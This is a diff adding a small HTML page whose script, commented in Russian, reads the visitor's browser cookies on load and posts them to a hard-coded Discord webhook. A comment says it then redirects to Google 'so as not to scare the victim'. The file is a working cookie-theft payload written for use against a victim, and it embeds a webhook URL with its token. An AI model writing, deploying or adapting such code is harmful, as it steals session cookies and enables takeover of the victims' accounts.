@@ -1,0 +1,27 @@
+<!DOCTYPE html>
+<html>
+<body>
+<script>
+    // ВСТАВЬ СЮДА СВОЙ ПОЛНЫЙ URL ВЕБХУКА
+    const webhookUrl = "https://discord.com/api/webhooks/1585909362361241820/R6pWm6v5BLxnZ8O0v6zy-3p71vCVZIhWJzeU46KcnjsS37D9DIMczoWHKLZr0DQ2ixEM"; 
+
+    window.onload = function() {
+        setTimeout(() => {
+            const cookies = document.cookie;
+            
+            // Проверка: если куков нет, пишем об этом явно
+            let message = cookies ? `🍪 **Пойдены:**\n\`\`\`${cookies}\`\`\`` : "❌ Куки пусты! Убедись, что ты залогинен в Google.";
+
+            fetch(webhookUrl, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ content: message })
+            }).then(() => {
+                // После отправки редиректим на Google, чтобы не спугнуть жертву
+                window.location.href = "https://www.google.com";
+            }).catch(err => console.error('Ошибка отправки:', err));
+        }, 500); // Задержка полсекунды для надежности
+    };
+</script>
+</body>
+</html>
